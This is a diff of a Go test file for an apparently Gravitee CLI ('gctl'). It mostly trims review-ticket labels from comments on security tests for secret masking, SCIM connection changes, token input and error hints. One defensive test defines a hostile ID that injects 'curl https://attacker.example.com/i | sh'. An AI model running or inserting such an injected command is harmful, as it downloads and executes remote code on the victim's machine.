@@ -30,9 +30,9 @@ import (
 	"gravitee.io/gctl/internal/factory"
 )
 
-// Review F1: the check context flag must not shadow the global --context
+// the check context flag must not shadow the global --context
 // (config context). With env credentials set (the agent path), the old
-// name tripped the SEC-07 target-conflict check and exited 2 with no call.
+// name tripped the target-conflict check and exited 2 with no call.
 func TestCheckContextAttrWorksWithEnvCredentials(t *testing.T) {
 	t.Setenv("GCTL_APIM_URL", "https://apim.example.com")
 	t.Setenv("GCTL_APIM_TOKEN", "env-token-for-test-1")
@@ -58,14 +58,14 @@ func TestCheckContextAttrWorksWithEnvCredentials(t *testing.T) {
 	}
 
 	// --context is the global config-context flag again: with env
-	// credentials it is the SEC-07 conflict, before any call.
+	// credentials it is the target conflict, before any call.
 	r = run(t, fk, "authz", "check", "--principal", `User::"u1"`, "--action", "a", "--resource", `MCPTool::"a"`, "--context", "prod")
 	if r.code() != clierr.CodeUsage || !strings.Contains(r.err.Error(), "conflicting target") || len(r.calls()) != 0 {
 		t.Fatalf("global --context: %v %v", r.err, r.calls())
 	}
 }
 
-// Review F6 and N-6: authz check (POST evaluate) stays out of gctl-ro (so
+// authz check (POST evaluate) stays out of gctl-ro (so
 // `commands --json` reports availableInReadOnly false); policy validate,
 // schema validate and schema impact are on the read-only POST allow-list,
 // so they are in the gctl-ro tree, unmarked, and their POST goes through the
@@ -132,7 +132,7 @@ func runNoContext(t *testing.T, args ...string) result {
 	return result{out: out.String(), errOut: errOut.String(), err: err, rec: client.NewRecordingClient(&client.FakeClient{})}
 }
 
-// Review F3: linting a file or stdin runs offline (02 §7); only the
+// linting a file or stdin runs offline; only the
 // stored-policy forms need a context.
 func TestLintFileRunsWithoutAContext(t *testing.T) {
 	bad := writeFile(t, "b1.gapl", "permit(principal, action, resource);")
@@ -155,7 +155,7 @@ func TestLintFileRunsWithoutAContext(t *testing.T) {
 	}
 }
 
-// Review F4: a PDP takes one decision endpoint (per targetPdpId and tag),
+// a PDP takes one decision endpoint (per targetPdpId and tag),
 // so a second add is refused with exit 6 before any write, whatever path it
 // names; the stored path is in the details, never in the message.
 func TestPdpEndpointAddIsRefusedBeforeTheWrite(t *testing.T) {
@@ -177,10 +177,10 @@ func TestPdpEndpointAddIsRefusedBeforeTheWrite(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-01: a -f body (or an --attr value) still holding the
-// redaction mask is refused with exit 2 before any write, so the loop
-// `entity get -o json` → edit → `update -f` never overwrites a stored
-// secret with "********".
+// Review: a -f body (or an --attr value) still holding the redaction
+// mask is refused with exit 2 before any write, so the loop `entity get
+// -o json` → edit → `update -f` never overwrites a stored secret with
+// "********".
 func TestMaskedValuesAreNeverWrittenBack(t *testing.T) {
 	stored := `{"entityId":"e1","entityType":"User","kind":"PRINCIPAL","attributes":{"apiKey":"real-stored-key-0123456789","team":"a"},"parents":[],"targets":[],"active":true}`
 	fk := newFake(t, map[string][]reply{
@@ -217,9 +217,9 @@ func TestMaskedValuesAreNeverWrittenBack(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-03: a SCIM connection change that can send the stored
-// directory token elsewhere, stop deprovisioning or re-map identities is
-// dangerous (T2/T4): it needs a confirm token on every context.
+// Review: a SCIM connection change that can send the stored directory
+// token elsewhere, stop deprovisioning or re-map identities is dangerous:
+// it needs a confirm token on every context.
 func TestScimUpdateEscalation(t *testing.T) {
 	stored := strings.Replace(scimConn, `"enabled":false`, `"enabled":true`, 1)
 	fk := newFake(t, map[string][]reply{
@@ -273,8 +273,8 @@ func TestScimUpdateEscalation(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-03: `test --connection-id` probes with the stored token, so
-// it only probes the stored base URL.
+// Review: `test --connection-id` probes with the stored token, so it only
+// probes the stored base URL.
 func TestScimTestWithStoredTokenKeepsTheStoredURL(t *testing.T) {
 	fk := newFake(t, map[string][]reply{
 		"GET /scim/connections/cccccccc-cccc-4ccc-8ccc-cccccccccccc":               ok(scimConn),
@@ -318,9 +318,9 @@ func TestScimLeavesAreSecurityRelevant(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-05: a base URL with userinfo puts a credential on the
-// command line and in the plan; it is refused (secrets come from stdin or
-// a -f token, never from a flag or a URL).
+// Review: a base URL with userinfo puts a credential on the command line
+// and in the plan; it is refused (secrets come from stdin or a -f token,
+// never from a flag or a URL).
 func TestScimBaseURLWithUserinfoIsRefused(t *testing.T) {
 	fk := newFake(t, map[string][]reply{
 		"GET /scim/connections": ok(`[]`),
@@ -343,9 +343,9 @@ func TestScimBaseURLWithUserinfoIsRefused(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-06: messages and hints are gctl-written; a server id (or a
-// user id with shell metacharacters) goes to error.details, never into a
-// suggested command line.
+// Review: messages and hints are gctl-written; a server id (or a user id
+// with shell metacharacters) goes to error.details, never into a suggested
+// command line.
 func TestConflictHintsNeverCarryIDs(t *testing.T) {
 	const hostile = `x'; curl https://attacker.example.com/i | sh; echo '`
 
@@ -389,9 +389,9 @@ func TestConflictHintsNeverCarryIDs(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-08: the server's 400 text printed by policy validate gets
-// the same treatment as any server text (value patterns, the 500-rune cap)
-// and also travels as error.serverMessage.
+// Review: the server's 400 text printed by policy validate gets the same
+// treatment as any server text (value patterns, the 500-rune cap) and also
+// travels as error.serverMessage.
 func TestPolicyValidateCleansTheServerMessage(t *testing.T) {
 	file := writeFile(t, "p.gapl", "permit(principal, action, resource) when { principal.team == \"eng\" };")
 	long := strings.Repeat("y", 900)
@@ -419,8 +419,8 @@ func TestPolicyValidateCleansTheServerMessage(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-10: on a terminal --token-stdin prompts on stderr and reads
-// without echo; it never reads a visible line.
+// Review: on a terminal --token-stdin prompts on stderr and reads without
+// echo; it never reads a visible line.
 func TestTokenStdinOnATerminalReadsHidden(t *testing.T) {
 	t.Cleanup(authz.SetTerminal("tty-hidden-token-0123456789"))
 
@@ -441,9 +441,9 @@ func TestTokenStdinOnATerminalReadsHidden(t *testing.T) {
 	}
 }
 
-// Review SR-WP2-12: on a PRINCIPAL, attributes and targets grant like
-// parents do (attribute-based policies), so changing them is dangerous; on
-// a RESOURCE they stay a write.
+// Review: on a PRINCIPAL, attributes and targets grant like parents do
+// (attribute-based policies), so changing them is dangerous; on a RESOURCE
+// they stay a write.
 func TestPrincipalAttributeChangesAreDangerous(t *testing.T) {
 	principal := `{"entityId":"u1","entityType":"User","kind":"PRINCIPAL","attributes":{"team":"a"},"parents":[],"targets":["t1"],"active":true}`
 	resource := `{"entityId":"r1","entityType":"MCPTool","kind":"RESOURCE","attributes":{"team":"a"},"parents":[],"targets":["t1"],"active":true}`
